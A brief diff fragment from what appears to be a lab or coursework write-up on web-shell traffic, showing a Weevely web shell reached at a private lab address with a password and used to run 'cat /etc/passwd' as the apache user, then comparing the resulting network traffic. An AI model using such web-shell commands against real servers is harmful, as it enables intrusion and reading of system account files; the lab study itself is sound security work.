@@ -287,7 +287,7 @@ Shell access confirmed as the apache user. The prompt showed `pippin:/var/www/ht
 **Commands:**
 ```bash
 weevely http://10.0.5.25/upload/wu_agent.php mysecretpass123
-weevely> cat /etc/passwd
+cat /etc/passwd
 ```
 
 The `/etc/passwd` output appeared in the Weevely terminal as expected. However, the network traffic carrying this exchange looked completely different from Deliverable 1.
